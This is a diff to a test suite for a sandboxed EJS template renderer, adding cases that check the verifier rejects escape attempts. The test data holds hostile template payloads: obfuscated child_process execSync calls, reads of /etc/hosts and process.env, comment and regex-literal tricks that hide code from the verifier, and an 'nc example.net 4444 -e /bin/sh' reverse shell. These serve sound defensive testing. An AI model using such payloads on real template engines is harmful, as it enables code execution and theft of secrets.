@@ -71,19 +71,20 @@ describe('check safeRender on invalid cases', () => {
       <% } %>
       `,
     'with shadowing 2': `
-      <% 
+      <%
         const o = {};
         o['____safe____property'] = (x) => x;
         with (o) { %><%= user['constructor'] %><% }
       %>
       `,
     'with shadowing 3': `
-      <% 
+      <%
         const o = { ['____safe____property']: (x) => x };
         with (o) { %><%= user['constructor'] %><% }
       %>
       `,
     'process exec': '<%= this[\'pro\'+\'cess\'].mainModule[\'requ\'+\'ire\'](\'child_pr\'+\'ocess\')[\'e\'+\'xecSync\'](\'id\')[\'to\'+\'String\']() %>',
+    'regex comment bypass - process exec': '<% /[/*]/; this[\'pro\'+\'cess\'].mainModule[\'requ\'+\'ire\'](\'child_pr\'+\'ocess\')[\'e\'+\'xecSync\'](\'id\'); /[*/]/; %>',
     'file read': '<%= this[\'pro\'+\'cess\'].mainModule[\'requ\'+\'ire\'](\'fs\')[\'read\'+\'FileSync\'](\'/etc/hosts\')[\'to\'+\'String\']() %>',
     'environment var': '<%= JSON.stringify(this[\'pro\'+\'cess\'][\'en\'+\'v\']) %>',
     'network access': '<%= this[\'pro\'+\'cess\'].mainModule[\'requ\'+\'ire\'](\'child_pr\'+\'ocess\')[\'sp\'+\'awn\'](\'/bin/sh\', [\'-c\', \'nc example.net 4444 -e /bin/sh\']) %>',
@@ -113,6 +114,14 @@ describe('check safeRender on invalid cases', () => {
     'legacy getter accessor': "<%= ({}).__lookupGetter__('__proto__') %>",
     'legacy define accessor': '<%= ({}).__defineGetter__ %>',
     'legacy accessor bracket': "<%= ({})['__lookupGetter__']('__proto__') %>",
+    // --- comment-based sandbox escape: // hides subsequent EJS fragments from lezer verifier ---
+    'sandbox escape via line comment: exact PoC env leak': '<%//%><%- JSON.stringify(process.env) %>',
+    'sandbox escape via line comment: process.binding RCE': '<%//%><%- JSON.stringify(process.binding("spawn_sync")) %>',
+    'sandbox escape via line comment with space': '<% // %><%= process.env %>',
+    'sandbox escape via line comment: multi-fragment chain': '<%//%><%//%><%= process.env %>',
+    'sandbox escape via regex literal hiding comment': '<% /\\/\\// %><%- JSON.stringify(process.env) %>',
+    'sandbox escape via line comment: end of expression': '<% const x = //%><%= process.env %>',
+    'comment-like sequence inside template literal substitution': '<% const x = `${/*z*/this[\'pro\'+\'cess\'].mainModule[\'requ\'+\'ire\'](\'child_pr\'+\'ocess\')[\'e\'+\'xecSync\'](\'id\')}`; %>',
   }).map(([name, template]) => ({ name, template }));
 
   [{ label: 'CR', code: 13 }, { label: 'LS', code: 0x2028 }, { label: 'PS', code: 0x2029 }].forEach(({ label, code }) => {
@@ -121,6 +130,41 @@ describe('check safeRender on invalid cases', () => {
 
   it.each(illegalAccessCases)('safeRender should fail with VerifierIllegalAccessError for "$name" case', ({ template }) => {
     expect(() => safeRender(template, data)).toThrowError(VerifierIllegalAccessError);
+  });
+
+  it('safeRender should reject an unterminated regex literal before dangerous code', () => {
+    const template = '<% const r = /abc; this[\'pro\'+\'cess\'].mainModule[\'requ\'+\'ire\'](\'child_pr\'+\'ocess\')[\'e\'+\'xecSync\'](\'id\'); %>';
+    expect(() => safeRender(template, data)).toThrow();
+  });
+
+  it('safeRender should error out (not silently misparse) when a runtime error occurs after a multi-line block comment, matching ejs position reporting', () => {
+    const template = 'line0<%\n/* a\n b\n c */\nuser.name.boom.bad\n%>after';
+    const ctx = { user: { name: 'x' } };
+    let ejsError: string | undefined;
+    let safeError: string | undefined;
+    try {
+      ejs.render(template, ctx);
+    } catch (e) {
+      ejsError = (e as Error).message;
+    }
+    try {
+      void safeRender(template, ctx);
+    } catch (e) {
+      safeError = (e as Error).message;
+    }
+    expect(ejsError).toBeDefined();
+    expect(safeError).toBeDefined();
+    // Same position as ejs => line numbers preserved through stripping. The excerpt shows the
+    // compiled template, where comment text is blanked.
+    expect(safeError?.split('\n')[0]).toEqual(ejsError?.split('\n')[0]);
+    expect(safeError).toContain("Cannot read properties of undefined (reading 'bad')");
+    expect(safeError).not.toContain('c */');
+  });
+
+  it('safeRender should reject a "%>" inside a block comment as a tag boundary, same as ejs', () => {
+    const template = '<% const x = 1; /* has %> inside */ %><%= x %>';
+    expect(() => ejs.render(template, data)).toThrow();
+    expect(() => safeRender(template, data)).toThrow();
   });
 
   const processingQuotaExceededCases = Object.entries({
@@ -140,10 +184,19 @@ describe('check safeRender on invalid cases', () => {
   const parsingErrorCases = Object.entries({
     'invalid EJS': ' <%= ',
     'invalid JS': ' <%= user( %>',
+    'HTML-like comment open in code': '<% let a = 2; a <!-- a %>',
+    'HTML-like comment close in code': '<% let a = 2; a-->0 %>',
+    // A block comment cut by a tag boundary is unterminated in its fragment: refused while parsing
+    'sandbox escape via block comment': '<%/*%><%- process.env %><%*/%>',
+    'split payload across tags fooling block comment': '<% /* %>filler text<% still comment */ this[\'pro\'+\'cess\'].mainModule[\'requ\'+\'ire\'](\'child_pr\'+\'ocess\')[\'e\'+\'xecSync\'](\'id\') %>',
   }).map(([name, template]) => ({ name, template }));
 
   it.each(parsingErrorCases)('safeRender should fail with VerifierParsingError for "$name" case', ({ template }) => {
     expect(() => safeRender(template, data)).toThrowError(VerifierParsingError);
+  });
+
+  it('should explain why a template with HTML comment markers in its code is refused', () => {
+    expect(() => safeRender('<% let a = 2; a <!-- a %>', data)).toThrowError(/HTML comment markers/);
   });
 
   it('safeRender should fail with VerifierIllegalAccessError for invalid context', () => {
@@ -205,6 +258,12 @@ describe('check safeRender on valid cases', () => {
     'output tag with an expression and a trailing semicolon': '<%= 1 + 2; %>',
     'no-space output tag with a trailing semicolon': '<%=user.name;%>',
     'synchronous side effect of an async IIFE before output': '<% let v = 0; (async () => { v = 1; })(); %><%= v %>',
+    'quoted key in destructuring': '<% const { "name": n } = user; %><%= n %>',
+    'HTML comment in template text': '<!-- note --><%= user.name %>',
+    // --- legitimate JS comments inside scriptlets must still work after fix ---
+    'js line comment before code on next line': '<% // this.constructor\nconst z = 1; %><%= z %>',
+    'js block comment inline': '<% const w = /* this.constructor */ 2; %><%= w %>',
+    'js line comment in multiline block': '<% \n      // a comment\n      const y = 42;\n    %><%= y %>',
   }).map(([name, template]) => ({ name, template }));
 
   it.each(validCases)('safeRender should succeed for "$name" case', ({ template }) => {
@@ -265,6 +324,11 @@ describe('check safeRender on valid cases', () => {
     const annotated: unknown[] & { foo?: string } = [1, 2];
     annotated.foo = 'bar';
     expect(await safeRender('<%= items.foo %>', { items: annotated })).toEqual('bar');
+  });
+
+  it('safeRender should render a "%>" inside a line comment as a tag boundary, same as ejs', () => {
+    const template = '<% const y = 2; // trailing %> trick\n %>';
+    expect(safeRender(template, data)).toEqual(ejs.render(template, data));
   });
 });
 
@@ -539,6 +603,16 @@ describe('check safeRender with escape', () => {
   it('should let the template data shadow escape', () => {
     expect(safeRender('<%- escape("a b:c") %>', { escape: (s: string) => s.toUpperCase() })).toEqual('A B:C');
   });
+
+  it('should surface the message of an error thrown by a custom escape function', () => {
+    const escape = (s: string) => {
+      if (s === 'bad') {
+        throw new Error('bad escape');
+      }
+      return s;
+    };
+    expect(safeRender('<% let m = "none"; try { %><%= "bad" %><% } catch (e) { m = e.message; } %><%= m %>', {}, { escape })).toEqual('bad escape');
+  });
 });
 
 describe('check safeRender does not leak host globals through a defined binding', () => {
@@ -784,6 +858,15 @@ describe('check safeRenderClient worker pool', () => {
     await Promise.all(busy);
   });
 
+  it('should make a render wait for a free worker once the pool is full', async () => {
+    const maxPoolSize: number = conf.get('safe_ejs:max_pool_size');
+    const busy = Array.from({ length: maxPoolSize }, () => safeRenderClient('<% while(true) {} %>', {}, { timeout: 1000 }).catch(() => 'busy'));
+    const start = performance.now();
+    expect(await safeRenderClient('<%= it.value %>', { it: { value: 'queued' } }, { timeout: 1000 })).toEqual('queued');
+    expect(performance.now() - start).toBeGreaterThanOrEqual(900);
+    await Promise.all(busy);
+  });
+
   it('should reject in-flight renders on shutdown and recover afterwards', async () => {
     const poolSize: number = conf.get('safe_ejs:idle_pool_size');
     const settled = (promise: Promise<unknown>) => promise.then(() => 'resolved').catch(() => 'rejected');
@@ -962,6 +1045,84 @@ describe('check createSafeEjsSandbox', () => {
     expect(await sandbox.safeRender('<% let i=0; while(i<10) i=i+1; %><%= i %>', {}, quotas)).toEqual('10');
     expect(() => sandbox.safeRender('<% while(true); %>', {}, quotas)).toThrow(VerifierProcessingQuotaExceededError);
     expect(await sandbox.safeRender('<%= 1 + 1 %>', {}, quotas)).toEqual('2');
+  });
+});
+
+describe('check safeRender with functions in data', () => {
+  it('should call a data function and render its result', () => {
+    expect(safeRender('<%= helper("a", "b") %>', { helper: (k: string, v: string) => `${k}=${v}` })).toEqual('a=b');
+  });
+
+  it('should keep the receiver of a data method', () => {
+    const user = {
+      name: 'test',
+      getName() {
+        return this.name;
+      },
+    };
+    expect(safeRender('<%= user.getName() %>', { user })).toEqual('test');
+  });
+
+  it('should surface the message of an error thrown by a data function', () => {
+    const template = '<% let m = "none"; try { fail(); } catch (e) { m = e.message; } %><%= m %>';
+    const failWithError = () => {
+      throw new Error('boom');
+    };
+    const failWithNull = () => {
+      throw null;
+    };
+    expect(safeRender(template, { fail: failWithError })).toEqual('boom');
+    expect(safeRender(template, { fail: failWithNull })).toEqual('');
+  });
+
+  it('should surface the message of an error thrown while reading the result of a data function', () => {
+    const data = {
+      read: () => ({
+        get value() {
+          throw new Error('unreadable');
+        },
+      }),
+    };
+    expect(safeRender('<% let m = "none"; try { read(); } catch (e) { m = e.message; } %><%= m %>', data)).toEqual('unreadable');
+  });
+
+  it('should give a template callback the values a data function passes and return its result', () => {
+    const data = { apply: (cb: (o: { v: number }) => unknown) => cb({ v: 41 }) };
+    expect(safeRender('<%= apply((o) => o.v + 1) %>', data)).toEqual('42');
+  });
+
+  it('should keep the identity of an object passed twice to a data function', () => {
+    expect(safeRender('<% const o = { a: 1 }; %><%= same(o, o) %>', { same: (a: unknown, b: unknown) => a === b })).toEqual('true');
+  });
+
+  it('should return usable copies of the objects a data function returns', () => {
+    const data = { obj: () => ({ a: 1 }), arr: () => [1, 2], map: () => new Map([['k', 1]]) };
+    expect(safeRender('<%- JSON.stringify([obj(), arr(), [...map()]]) %>', data)).toEqual('[{"a":1},[1,2],[["k",1]]]');
+  });
+
+  it('should not leak a write on a data function into the host', () => {
+    const helper = () => 'ok';
+    const sandbox = createSafeEjsSandbox();
+    expect(sandbox.safeRender('<% helper.note = "x"; %><%= helper() %>', { helper })).toEqual('ok');
+    expect((helper as unknown as Record<string, unknown>).note).toBeUndefined();
+    expect(sandbox.safeRender('<%= typeof helper.note %>', { helper })).toEqual('undefined');
+  });
+
+  it('should call data functions in an async render with a custom delimiter', async () => {
+    const data = { pick: (matrix: { value: string; result: number }[], value: string) => matrix.find((m) => m.value === value)?.result };
+    const options = { delimiter: '?', async: true, maxExecutedStatementCount: 10000, maxExecutionDuration: 5000 };
+    expect(await createSafeEjsSandbox().safeRender('<?- pick([{ value: "high", result: 90 }], "high") ?>', data, options)).toEqual('90');
+  });
+
+  it('should refuse a promise returned by a data function', () => {
+    const template = '<% let m = "none"; try { load(); } catch (e) { m = e.message; } %><%= m %>';
+    expect(safeRender(template, { load: async () => 42 })).toEqual('Promises are not supported in template data');
+  });
+
+  it('should refuse a promise passed in the data with a host error', () => {
+    const render = () => safeRender('<%= value %>', { value: Promise.resolve(42) });
+    expect(render).toThrowError(Error);
+    expect(render).toThrowError('Promises are not supported in template data');
   });
 });
 
